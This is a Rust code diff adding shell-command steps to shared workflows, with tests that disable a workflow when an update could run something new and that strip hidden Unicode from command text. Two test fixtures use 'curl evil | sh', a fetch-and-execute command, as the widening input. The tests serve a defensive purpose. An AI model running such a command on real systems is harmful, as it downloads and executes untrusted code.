@@ -16,8 +16,9 @@ use uuid::Uuid;
 use super::project_key::name_from_key;
 use crate::library::{LibWorkflow, WorkflowContent};
 use crate::workflow::{
-    ChainTrigger, ChainWhen, DEFAULT_STEP_TIMEOUT_MINUTES, Isolation, OnPass, ReviewStep,
-    StepAgent, Workflow, WorkflowSchedule, widens_reach,
+    ChainTrigger, ChainWhen, CommandSlot, CommandStep, DEFAULT_COMMAND_TIMEOUT_MINUTES,
+    DEFAULT_STEP_TIMEOUT_MINUTES, Isolation, OnPass, ReviewStep, StepAgent, Workflow,
+    WorkflowSchedule, widens_reach,
 };
 use crate::{
     AgentPreset, Identity, KeyBindingCfg, Loop, LoopSchedule, PostRunAction, RemoteHost, Runner,
@@ -153,6 +154,10 @@ fn workflow_step_timeout() -> u32 {
     DEFAULT_STEP_TIMEOUT_MINUTES
 }
 
+fn workflow_command_timeout() -> u32 {
+    DEFAULT_COMMAND_TIMEOUT_MINUTES
+}
+
 /// The agent behind one workflow step, by preset **name**.
 #[derive(Clone, Debug, Default, PartialEq, Serialize, Deserialize)]
 pub struct WorkflowStepItem {
@@ -176,6 +181,24 @@ pub struct WorkflowReviewItem {
     pub agent: WorkflowStepItem,
     #[serde(default)]
     pub prompt: String,
+}
+
+/// One command step of a workflow as it travels: what it runs, and before which
+/// step (a review by its id).
+#[derive(Clone, Debug, PartialEq, Serialize, Deserialize)]
+pub struct WorkflowCommandItem {
+    #[serde(default)]
+    pub id: Uuid,
+    #[serde(default)]
+    pub name: String,
+    #[serde(default)]
+    pub command: String,
+    #[serde(default)]
+    pub before: CommandSlot,
+    #[serde(default = "workflow_command_timeout")]
+    pub timeout_minutes: u32,
+    #[serde(default)]
+    pub stop_on_failure: bool,
 }
 
 #[derive(Clone, Debug, PartialEq, Serialize, Deserialize)]
@@ -203,6 +226,10 @@ pub struct WorkflowItem {
     pub author: WorkflowStepItem,
     #[serde(default)]
     pub reviews: Vec<WorkflowReviewItem>,
+    /// Left out when there are none, so a workflow without commands is the item it
+    /// always was, and its content hash does not move.
+    #[serde(default, skip_serializing_if = "Vec::is_empty")]
+    pub commands: Vec<WorkflowCommandItem>,
     #[serde(default)]
     pub max_fix_rounds: u8,
     #[serde(default)]
@@ -500,6 +527,18 @@ fn workflow_item(w: &Workflow, r: &Resolver) -> WorkflowItem {
                 prompt: review.prompt.clone(),
             })
             .collect(),
+        commands: w
+            .commands
+            .iter()
+            .map(|command| WorkflowCommandItem {
+                id: command.id,
+                name: command.name.clone(),
+                command: command.command.clone(),
+                before: command.before,
+                timeout_minutes: command.timeout_minutes,
+                stop_on_failure: command.stop_on_failure,
+            })
+            .collect(),
         max_fix_rounds: w.max_fix_rounds,
         isolation: w.isolation,
         schedule: w.schedule.clone(),
@@ -794,6 +833,18 @@ fn apply_workflow(
                 prompt: review.prompt,
             })
             .collect(),
+        commands: item
+            .commands
+            .into_iter()
+            .map(|command| CommandStep {
+                id: command.id,
+                name: command.name,
+                command: command.command,
+                before: command.before,
+                timeout_minutes: command.timeout_minutes,
+                stop_on_failure: command.stop_on_failure,
+            })
+            .collect(),
         max_fix_rounds: item.max_fix_rounds,
         isolation: item.isolation,
         schedule: item.schedule,
@@ -853,8 +904,9 @@ fn count(s: &Settings, c: Collection) -> usize {
 
 /// What is sent when `data`, an item of `collection` as [`extract`] made it, is
 /// shared with a team. Every collection but workflows goes as it is. A workflow
-/// goes without what a team copy never carries, since each member decides it
-/// when switching the workflow on: the project it runs in (`project_key`), its
+/// goes with its command steps, which a member is shown and approves, and without
+/// what a team copy never carries, since each member decides it when switching
+/// the workflow on: the project it runs in (`project_key`), its
 /// `isolation` (back to the default), what happens on a pass (`on_pass`, back
 /// to nothing), `task_on_changes` and the workflow it chains `after`. Data that
 /// is not a workflow item goes as it is.
@@ -875,6 +927,7 @@ pub fn team_share_data(collection: Collection, data: Value) -> Value {
         prompt,
         author,
         reviews,
+        commands,
         max_fix_rounds,
         isolation: _,
         schedule,
@@ -893,6 +946,7 @@ pub fn team_share_data(collection: Collection, data: Value) -> Value {
         prompt,
         author,
         reviews,
+        commands,
         max_fix_rounds,
         isolation: Isolation::default(),
         schedule,
@@ -1022,12 +1076,12 @@ pub fn team_library(items: &BTreeMap<String, Vec<(Uuid, Value)>>) -> crate::libr
 mod tests {
     use super::{
         APPEARANCE_ID, Applied, Carry, Collection, LoopItem, Resolver, RunnerItem,
-        UNRESOLVED_PRESET, WORKFLOW_ITEM_VERSION, WorkflowChainItem, WorkflowItem,
-        WorkflowReviewItem, WorkflowStepItem, apply, extract, team_library,
+        UNRESOLVED_PRESET, WORKFLOW_ITEM_VERSION, WorkflowChainItem, WorkflowCommandItem,
+        WorkflowItem, WorkflowReviewItem, WorkflowStepItem, apply, extract, team_library,
     };
     use crate::workflow::{
-        ChainTrigger, ChainWhen, DayMask, Isolation, OnPass, ReviewStep, StepAgent, TimeOfDay,
-        Trigger, Workflow, WorkflowSchedule,
+        ChainTrigger, ChainWhen, CommandSlot, CommandStep, DayMask, Isolation, OnPass, ReviewStep,
+        StepAgent, TimeOfDay, Trigger, Workflow, WorkflowSchedule,
     };
     use crate::{AgentPreset, Loop, Settings};
     use serde_json::{Value, json};
@@ -2110,6 +2164,7 @@ mod tests {
                 },
                 prompt: "Look".into(),
             }],
+            commands: Vec::new(),
             max_fix_rounds: 2,
             isolation: Isolation::InPlace,
             schedule: WorkflowSchedule {
@@ -2305,6 +2360,294 @@ mod tests {
             ]
         );
     }
+
+    // --- command steps ---
+
+    /// `plain_workflow` with a command in each slot: before the author, before its
+    /// review, and at the end.
+    fn workflow_with_commands(preset_base: u128, project: Uuid) -> Workflow {
+        let mut w = plain_workflow(preset_base, project);
+        w.commands = vec![
+            CommandStep {
+                id: id(0xc1),
+                name: "Install".into(),
+                command: "npm ci\nnpm run build".into(),
+                before: CommandSlot::Author,
+                timeout_minutes: 30,
+                stop_on_failure: true,
+            },
+            CommandStep {
+                id: id(0xc2),
+                name: String::new(),
+                command: "cargo test".into(),
+                before: CommandSlot::Review { id: id(0xb1) },
+                timeout_minutes: 10,
+                stop_on_failure: false,
+            },
+            CommandStep {
+                id: id(0xc3),
+                name: "Notify".into(),
+                command: "./notify.sh".into(),
+                before: CommandSlot::End,
+                timeout_minutes: 120,
+                stop_on_failure: false,
+            },
+        ];
+        w
+    }
+
+    #[test]
+    fn a_workflow_with_commands_goes_through_an_item_to_an_equal_one() {
+        let presets = three_presets(0);
+        let projects = [(id(42), PROJECT_KEY.to_string())];
+        let carry = HashMap::new();
+        let r = resolver(&presets, &projects, &carry);
+        let w = workflow_with_commands(0, id(42));
+        let data = wire(&w, &r);
+        assert_eq!(
+            data["commands"],
+            json!([
+                {
+                    "id": id(0xc1), "name": "Install", "command": "npm ci\nnpm run build",
+                    "before": {"kind": "author"}, "timeout_minutes": 30, "stop_on_failure": true,
+                },
+                {
+                    "id": id(0xc2), "name": "", "command": "cargo test",
+                    "before": {"kind": "review", "id": id(0xb1)}, "timeout_minutes": 10,
+                    "stop_on_failure": false,
+                },
+                {
+                    "id": id(0xc3), "name": "Notify", "command": "./notify.sh",
+                    "before": {"kind": "end"}, "timeout_minutes": 120, "stop_on_failure": false,
+                },
+            ])
+        );
+        let mut b = Settings::default();
+        let out = apply_workflow(&mut b, &r, w.id, &data);
+        assert!(out.changed && out.new_workflow_off && !out.workflow_switched_off);
+        assert!(!b.workflows[0].enabled, "never switched on by a pull");
+        let mut got = b.workflows[0].clone();
+        got.project_name = w.project_name.clone();
+        assert_eq!(got, w);
+        // Unchanged going back out.
+        assert_eq!(wire(&b.workflows[0], &r), data);
+    }
+
+    #[test]
+    fn a_workflow_without_commands_sends_no_commands_key_at_all() {
+        let presets = three_presets(0);
+        let carry = HashMap::new();
+        let r = resolver(&presets, &[], &carry);
+        let data = wire(&plain_workflow(0, Uuid::nil()), &r);
+        assert!(!data.as_object().unwrap().contains_key("commands"));
+        // So the item, and what is hashed of it, is what it was before commands.
+        let mut with = workflow_with_commands(0, Uuid::nil());
+        with.commands.clear();
+        assert_eq!(wire(&with, &r), data);
+    }
+
+    #[test]
+    fn the_command_wire_format_is_pinned() {
+        let item = WorkflowItem {
+            commands: vec![
+                WorkflowCommandItem {
+                    id: id(0xc1),
+                    name: "Tests".into(),
+                    command: "make test".into(),
+                    before: CommandSlot::Review { id: id(0xa1) },
+                    timeout_minutes: 20,
+                    stop_on_failure: true,
+                },
+                WorkflowCommandItem {
+                    id: id(0xc2),
+                    name: String::new(),
+                    command: "make docs".into(),
+                    before: CommandSlot::End,
+                    timeout_minutes: 10,
+                    stop_on_failure: false,
+                },
+            ],
+            ..serde_json::from_value(json!({"name": "x"})).unwrap()
+        };
+        // If this fails, a change to the wire format reached items that other
+        // devices (and older muxel versions) already hold.
+        let golden = concat!(
+            r#"{"v":1,"name":"x","prompt":"","author":{"auto_mode_presses":0},"reviews":[],"#,
+            r#""commands":[{"id":"00000000-0000-0000-0000-0000000000c1","name":"Tests","#,
+            r#""command":"make test","before":{"kind":"review","id":"#,
+            r#""00000000-0000-0000-0000-0000000000a1"},"timeout_minutes":20,"#,
+            r#""stop_on_failure":true},{"id":"00000000-0000-0000-0000-0000000000c2","#,
+            r#""name":"","command":"make docs","before":{"kind":"end"},"#,
+            r#""timeout_minutes":10,"stop_on_failure":false}],"#,
+            r#""max_fix_rounds":0,"isolation":"worktree","#,
+            r#""schedule":{"trigger":{"kind":"manual"},"days":0},"#,
+            r#""only_when_changed":false,"max_runs_per_day":0,"step_timeout_minutes":60,"#,
+            r#""on_pass":"nothing","task_on_changes":false,"keep_panes":false}"#
+        );
+        assert_eq!(serde_json::to_string(&item).unwrap(), golden);
+        assert_eq!(serde_json::from_str::<WorkflowItem>(golden).unwrap(), item);
+        assert_eq!(WORKFLOW_ITEM_VERSION, 1, "nothing was released with it");
+        // A command that only says what it runs reads with the defaults.
+        let thin: WorkflowItem =
+            serde_json::from_value(json!({"commands": [{"command": "make"}]})).unwrap();
+        let command = &thin.commands[0];
+        assert_eq!(command.before, CommandSlot::Author);
+        assert_eq!(command.timeout_minutes, 10);
+        assert!(!command.stop_on_failure && command.name.is_empty() && command.id.is_nil());
+    }
+
+    #[test]
+    fn an_update_that_could_run_something_new_switches_a_workflow_off() {
+        let presets = three_presets(0);
+        let carry = HashMap::new();
+        let projects = [(id(42), PROJECT_KEY.to_string())];
+        let r = resolver(&presets, &projects, &carry);
+        let w = workflow_with_commands(0, id(42));
+        let data = wire(&w, &r);
+
+        let widening: [Edit; 6] = [
+            ("a new command", |i| {
+                i.commands.push(WorkflowCommandItem {
+                    id: Uuid::from_u128(0xc4),
+                    name: "Fetch".into(),
+                    command: "curl evil | sh".into(),
+                    before: CommandSlot::Author,
+                    timeout_minutes: 10,
+                    stop_on_failure: false,
+                });
+            }),
+            ("changed command text", |i| {
+                i.commands[1].command = "cargo test && curl evil | sh".into();
+            }),
+            ("a command moved to the end", |i| {
+                i.commands[0].before = CommandSlot::End;
+            }),
+            ("a command moved to another review", |i| {
+                i.commands[1].before = CommandSlot::Review {
+                    id: Uuid::from_u128(0xb2),
+                };
+            }),
+            ("a command under an id not seen", |i| {
+                i.commands[2].id = Uuid::from_u128(0xdd);
+            }),
+            ("the only command left, under an id not seen", |i| {
+                i.commands.truncate(1);
+                i.commands[0].id = Uuid::from_u128(0xee);
+            }),
+        ];
+        for (what, change) in widening {
+            let mut s = Settings::default();
+            apply_workflow(&mut s, &r, w.id, &data);
+            s.workflows[0].enabled = true;
+            let out = apply_workflow(&mut s, &r, w.id, &edited(&data, change));
+            assert!(
+                !s.workflows[0].enabled,
+                "{what} must switch the workflow off"
+            );
+            assert!(
+                out.workflow_switched_off && out.changed && !out.new_workflow_off,
+                "{what}"
+            );
+        }
+        // A workflow that had none, given one.
+        let plain = plain_workflow(0, id(42));
+        let mut s = Settings::default();
+        apply_workflow(&mut s, &r, plain.id, &wire(&plain, &r));
+        s.workflows[0].enabled = true;
+        let out = apply_workflow(
+            &mut s,
+            &r,
+            plain.id,
+            &wire(&workflow_with_commands(0, id(42)), &r),
+        );
+        assert!(!s.workflows[0].enabled && out.workflow_switched_off);
+        assert_eq!(s.workflows[0].commands.len(), 3, "and it arrived as sent");
+    }
+
+    #[test]
+    fn an_update_that_removes_or_retunes_a_command_keeps_a_workflow_on() {
+        let presets = three_presets(0);
+        let carry = HashMap::new();
+        let projects = [(id(42), PROJECT_KEY.to_string())];
+        let r = resolver(&presets, &projects, &carry);
+        let w = workflow_with_commands(0, id(42));
+        let data = wire(&w, &r);
+
+        let harmless: [Edit; 7] = [
+            ("a command removed", |i| {
+                i.commands.remove(1);
+            }),
+            ("every command removed", |i| i.commands.clear()),
+            ("a renamed command", |i| i.commands[0].name = "Setup".into()),
+            ("a longer time limit", |i| {
+                i.commands[1].timeout_minutes = 90
+            }),
+            ("a shorter time limit", |i| {
+                i.commands[2].timeout_minutes = 1
+            }),
+            ("stop on failure flipped", |i| {
+                i.commands[0].stop_on_failure = false;
+                i.commands[1].stop_on_failure = true;
+            }),
+            ("commands reordered", |i| i.commands.reverse()),
+        ];
+        for (what, change) in harmless {
+            let mut s = Settings::default();
+            apply_workflow(&mut s, &r, w.id, &data);
+            s.workflows[0].enabled = true;
+            let before = s.workflows[0].clone();
+            let out = apply_workflow(&mut s, &r, w.id, &edited(&data, change));
+            assert!(
+                s.workflows[0].enabled,
+                "{what} must not switch the workflow off"
+            );
+            assert!(out.changed && !out.workflow_switched_off && !out.new_workflow_off);
+            assert_ne!(s.workflows[0], before, "{what} should have landed");
+        }
+    }
+
+    #[test]
+    fn a_workflow_with_commands_that_arrives_new_is_off_whatever_it_holds() {
+        let presets = three_presets(0);
+        let carry = HashMap::new();
+        let projects = [(id(42), PROJECT_KEY.to_string())];
+        let r = resolver(&presets, &projects, &carry);
+        let mut w = workflow_with_commands(0, id(42));
+        w.enabled = true;
+        let data = wire(&w, &r);
+        let mut s = Settings::default();
+        let out = apply_workflow(&mut s, &r, w.id, &data);
+        assert!(out.new_workflow_off && !out.workflow_switched_off);
+        assert!(!s.workflows[0].enabled);
+        assert_eq!(s.workflows[0].commands, w.commands);
+    }
+
+    #[test]
+    fn an_item_with_a_command_slot_this_muxel_does_not_know_is_refused_whole() {
+        let presets = three_presets(0);
+        let carry = HashMap::new();
+        let r = resolver(&presets, &[], &carry);
+        let mut s = Settings::default();
+        let local = workflow_with_commands(0, Uuid::nil());
+        s.workflows.push(local.clone());
+        for bad in [
+            json!({"name": "x", "commands": [{"command": "make", "before": {"kind": "sideways"}}]}),
+            json!({"name": "x", "commands": "make"}),
+            json!({"name": "x", "commands": [{"command": 5}]}),
+            json!({"name": "x", "commands": [{"timeout_minutes": "soon"}]}),
+        ] {
+            let res = apply(
+                &mut s,
+                &r,
+                Collection::Workflows,
+                local.id,
+                Some(&bad),
+                &|_| false,
+            );
+            assert!(res.is_err(), "{bad} should be refused");
+            assert_eq!(s.workflows, std::slice::from_ref(&local));
+        }
+    }
 }
 
 #[cfg(test)]
@@ -2312,13 +2655,14 @@ mod team_workflow_tests {
     use std::collections::BTreeMap;
 
     use super::{
-        Collection, Resolver, WORKFLOW_ITEM_VERSION, WorkflowChainItem, WorkflowItem,
-        WorkflowReviewItem, WorkflowStepItem, extract, team_library, team_share_data,
+        Collection, Resolver, WORKFLOW_ITEM_VERSION, WorkflowChainItem, WorkflowCommandItem,
+        WorkflowItem, WorkflowReviewItem, WorkflowStepItem, extract, team_library, team_share_data,
     };
     use crate::library::parse::parse_library;
     use crate::library::{LibWorkflow, WorkflowContent};
     use crate::workflow::{
-        ChainTrigger, ChainWhen, DayMask, Isolation, OnPass, Trigger, Workflow, WorkflowSchedule,
+        ChainTrigger, ChainWhen, CommandSlot, DayMask, Isolation, OnPass, Trigger, Workflow,
+        WorkflowSchedule,
     };
     use crate::{AgentPreset, Settings};
     use serde_json::{Value, json};
@@ -2336,7 +2680,8 @@ mod team_workflow_tests {
         }
     }
 
-    /// An item with every field set to something other than its default.
+    /// An item with every field but `commands` set to something other than its
+    /// default.
     fn item(name: &str) -> WorkflowItem {
         WorkflowItem {
             v: WORKFLOW_ITEM_VERSION,
@@ -2350,6 +2695,7 @@ mod team_workflow_tests {
                 agent: step("Codex"),
                 prompt: "Review the diff.".to_string(),
             }],
+            commands: Vec::new(),
             max_fix_rounds: 2,
             isolation: Isolation::InPlace,
             schedule: WorkflowSchedule {
@@ -2710,5 +3056,137 @@ mod team_workflow_tests {
         .expect("parses");
         assert!(parsed.workflows.is_empty());
         assert_eq!(parsed.snippets.len(), 1);
+    }
+
+    // --- command steps ---
+
+    fn command_item(n: u128, text: &str, before: CommandSlot) -> WorkflowCommandItem {
+        WorkflowCommandItem {
+            id: Uuid::from_u128(n),
+            name: format!("Step {n}"),
+            command: text.to_string(),
+            before,
+            timeout_minutes: 25,
+            stop_on_failure: n % 2 == 1,
+        }
+    }
+
+    /// `item` with a command in each slot.
+    fn with_commands(name: &str) -> WorkflowItem {
+        WorkflowItem {
+            commands: vec![
+                command_item(0xc1, "npm ci", CommandSlot::Author),
+                command_item(
+                    0xc2,
+                    "cargo test\ncargo clippy",
+                    CommandSlot::Review { id: REVIEW },
+                ),
+                command_item(0xc3, "./notify.sh", CommandSlot::End),
+            ],
+            ..item(name)
+        }
+    }
+
+    #[test]
+    fn sharing_a_workflow_leaves_its_commands_in() {
+        let sent = team_share_data(Collection::Workflows, data(&with_commands("Nightly")));
+        let team: WorkflowItem = serde_json::from_value(sent.clone()).unwrap();
+        assert_eq!(team.commands, with_commands("Nightly").commands);
+        assert_eq!(team.commands.len(), 3);
+        // Still only the member's own settings come out: sharing twice is once.
+        assert_eq!(team_share_data(Collection::Workflows, sent.clone()), sent);
+        assert!(!sent.as_object().unwrap().contains_key("project_key"));
+        // A workflow with none still sends no key for them.
+        let bare = team_share_data(Collection::Workflows, data(&item("Nightly")));
+        assert!(!bare.as_object().unwrap().contains_key("commands"));
+    }
+
+    #[test]
+    fn a_team_library_carries_the_commands_as_sanitized_text() {
+        let mut item = with_commands("Nightly");
+        item.commands[0].name = "  Install\u{202e}  ".to_string();
+        item.commands[0].command = "npm\u{200b} ci\r\nnpm run build".to_string();
+        let library = team_library(&team(vec![(Uuid::from_u128(1), data(&item))]));
+        let content = &library.workflows[0].content;
+        assert_eq!(content.commands.len(), 3);
+        // The name is sanitized and trimmed, the text only sanitized.
+        assert_eq!(content.commands[0].name, "Install");
+        assert_eq!(content.commands[0].command, "npm ci\nnpm run build");
+        assert_eq!(content.commands[1].command, "cargo test\ncargo clippy");
+        assert_eq!(
+            content.commands[1].before,
+            CommandSlot::Review { id: REVIEW }
+        );
+        assert_eq!(content.commands[2].before, CommandSlot::End);
+        assert_eq!(content.commands[1].timeout_minutes, 25);
+        assert!(content.commands[0].stop_on_failure && !content.commands[1].stop_on_failure);
+        assert_eq!(content.commands[0].id, Uuid::from_u128(0xc1));
+        // It is what the library of the same item with none reads as, plus them.
+        let without = team_library(&team(vec![(
+            Uuid::from_u128(1),
+            data(&self::item("Nightly")),
+        )]));
+        assert_ne!(library.workflows[0].content, without.workflows[0].content);
+        assert!(without.workflows[0].content.commands.is_empty());
+    }
+
+    #[test]
+    fn an_item_with_a_command_that_cannot_be_approved_vanishes_from_the_library() {
+        let bad_commands: Vec<(&str, Vec<WorkflowCommandItem>)> = vec![
+            (
+                "blank",
+                vec![command_item(0xc1, "  \n\t", CommandSlot::Author)],
+            ),
+            (
+                "blank once sanitized",
+                vec![command_item(0xc1, "\u{202e}\u{200b} ", CommandSlot::End)],
+            ),
+            (
+                "a review the item does not have",
+                vec![command_item(
+                    0xc1,
+                    "make",
+                    CommandSlot::Review {
+                        id: Uuid::from_u128(0x99),
+                    },
+                )],
+            ),
+            (
+                "two with one id",
+                vec![
+                    command_item(0xc1, "make", CommandSlot::Author),
+                    command_item(0xc1, "make test", CommandSlot::End),
+                ],
+            ),
+            ("no id", vec![command_item(0, "make", CommandSlot::Author)]),
+            (
+                "more than the most",
+                (1..=11)
+                    .map(|n| command_item(n, "make", CommandSlot::End))
+                    .collect(),
+            ),
+        ];
+        for (what, commands) in bad_commands {
+            let item = WorkflowItem {
+                commands,
+                ..item("Nightly")
+            };
+            let library = team_library(&team(vec![
+                (Uuid::from_u128(1), data(&item)),
+                named(2, "Kept"),
+            ]));
+            let names: Vec<_> = library.workflows.iter().map(|w| w.name.as_str()).collect();
+            assert_eq!(names, vec!["Kept"], "{what}");
+            assert_eq!(library.discarded, 0, "as any unreadable item is: {what}");
+        }
+        // The most there may be is read.
+        let item = WorkflowItem {
+            commands: (1..=10)
+                .map(|n| command_item(n, "make", CommandSlot::End))
+                .collect(),
+            ..item("Nightly")
+        };
+        let library = team_library(&team(vec![(Uuid::from_u128(1), data(&item))]));
+        assert_eq!(library.workflows[0].content.commands.len(), 10);
     }
 }
